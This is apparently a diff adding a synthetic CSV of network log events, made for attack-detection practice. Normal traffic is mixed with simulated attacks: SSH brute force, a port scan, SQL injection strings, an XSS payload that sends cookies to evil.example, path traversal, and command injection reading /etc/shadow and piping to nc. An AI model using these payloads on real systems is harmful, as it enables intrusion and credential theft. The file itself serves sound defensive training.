@@ -1,0 +1,113 @@
+timestamp,source_ip,destination_port,protocol,event_type,request_data,bytes_transferred,user_agent
+09:05,192.168.1.12,443,HTTPS,LOGIN_SUCCESS,POST /login user=priya,512,Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0
+,192.168.1.12,443,HTTPS,WEB_REQUEST,GET /dashboard,18230,Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0
+,192.168.1.14,443,HTTPS,WEB_REQUEST,GET /products?id=42,9120,Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0
+,192.168.1.21,443,HTTPS,WEB_REQUEST,GET /search?q=wireless+mouse,11450,Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0
+09:40,192.168.1.21,22,SSH,LOGIN_SUCCESS,ssh rahul@server,0,OpenSSH_9.6
+,45.33.12.7,22,SSH,LOGIN_FAILED,ssh root@server password attempt 1,0,libssh2_1.10
+,45.33.12.7,22,SSH,LOGIN_FAILED,ssh root@server password attempt 2,0,libssh2_1.10
+,45.33.12.7,22,SSH,LOGIN_FAILED,ssh root@server password attempt 3,0,libssh2_1.10
+,45.33.12.7,22,SSH,LOGIN_FAILED,ssh root@server password attempt 4,0,libssh2_1.10
+,45.33.12.7,22,SSH,LOGIN_FAILED,ssh root@server password attempt 5,0,libssh2_1.10
+,45.33.12.7,22,SSH,LOGIN_FAILED,ssh root@server password attempt 6,0,libssh2_1.10
+,45.33.12.7,22,SSH,LOGIN_FAILED,ssh root@server password attempt 7,0,libssh2_1.10
+,192.168.1.14,443,HTTPS,WEB_REQUEST,GET /cart,6400,Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0
+,185.220.101.4,21,TCP,CONNECTION,SYN probe,60,
+,185.220.101.4,22,TCP,CONNECTION,SYN probe,60,
+,185.220.101.4,23,TCP,CONNECTION,SYN probe,60,
+,185.220.101.4,25,TCP,CONNECTION,SYN probe,60,
+,185.220.101.4,53,TCP,CONNECTION,SYN probe,60,
+,185.220.101.4,80,TCP,CONNECTION,SYN probe,60,
+,185.220.101.4,110,TCP,CONNECTION,SYN probe,60,
+,185.220.101.4,143,TCP,CONNECTION,SYN probe,60,
+,185.220.101.4,443,TCP,CONNECTION,SYN probe,60,
+,185.220.101.4,445,TCP,CONNECTION,SYN probe,60,
+,185.220.101.4,1433,TCP,CONNECTION,SYN probe,60,
+,185.220.101.4,3306,TCP,CONNECTION,SYN probe,60,
+,185.220.101.4,3389,TCP,CONNECTION,SYN probe,60,
+,185.220.101.4,8080,TCP,CONNECTION,SYN probe,60,
+,192.168.1.30,443,HTTPS,WEB_REQUEST,GET /orders?page=2,15200,Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0
+,103.21.244.15,80,HTTP,WEB_REQUEST,"/login?user=admin' OR '1'='1&pass=x",820,sqlmap/1.8.2#stable
+,103.21.244.15,80,HTTP,WEB_REQUEST,/products?id=1 UNION SELECT username password FROM users,910,sqlmap/1.8.2#stable
+,103.21.244.15,80,HTTP,WEB_REQUEST,/products?id=1 AND sleep(5),640,sqlmap/1.8.2#stable
+,77.88.55.60,443,HTTPS,WEB_REQUEST,/comment?text=<script>document.location='http://evil.example/?c='+document.cookie</script>,1200,Mozilla/5.0 (X11; Linux x86_64) Firefox/133.0
+,77.88.55.60,443,HTTPS,WEB_REQUEST,/profile?bio=%3Cimg%20src%3Dx%20onerror%3Dalert(1)%3E,980,Mozilla/5.0 (X11; Linux x86_64) Firefox/133.0
+,192.168.1.12,443,HTTPS,WEB_REQUEST,GET /help,4300,Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0
+,162.247.74.27,80,HTTP,WEB_REQUEST,/download?file=../../../../etc/passwd,450,curl/8.5.0
+,162.247.74.27,80,HTTP,WEB_REQUEST,/download?file=..%2f..%2fwindows%2fwin.ini,470,curl/8.5.0
+,5.188.62.140,8080,HTTP,WEB_REQUEST,/tools/ping?host=8.8.8.8; cat /etc/shadow,530,python-requests/2.31
+,5.188.62.140,8080,HTTP,WEB_REQUEST,/tools/ping?host=1.1.1.1 | nc 5.188.62.140 4444,560,python-requests/2.31
+02:47,192.168.1.50,443,HTTPS,LOGIN_SUCCESS,POST /login user=finance_admin,512,Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0
+,10.0.0.23,21,FTP,FILE_TRANSFER,RETR customer_database_backup.sql,157286400,FileZilla/3.66
+,192.168.1.21,443,HTTPS,WEB_REQUEST,GET /reports/monthly.pdf,2400000,Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0
+,141.98.11.5,80,HTTP,WEB_REQUEST,/admin/,300,Mozilla/5.00 (Nikto/2.5.0)
+,203.0.113.66,443,HTTPS,CONNECTION,TLS handshake,1500,
+,300.12.4.1,80,HTTP,WEB_REQUEST,GET /,200,
+,239.255.255.250,1900,UDP,CONNECTION,SSDP discover,120,
+,192.168.1.14,443,HTTPS,WEB_REQUEST,GET /account/settings,7300,Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,91.240.118.9,80,HTTP,WEB_REQUEST,GET /,150,Go-http-client/1.1
+,192.168.1.30,443,HTTPS,WEB_REQUEST,GET /logout,900,Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/131.0
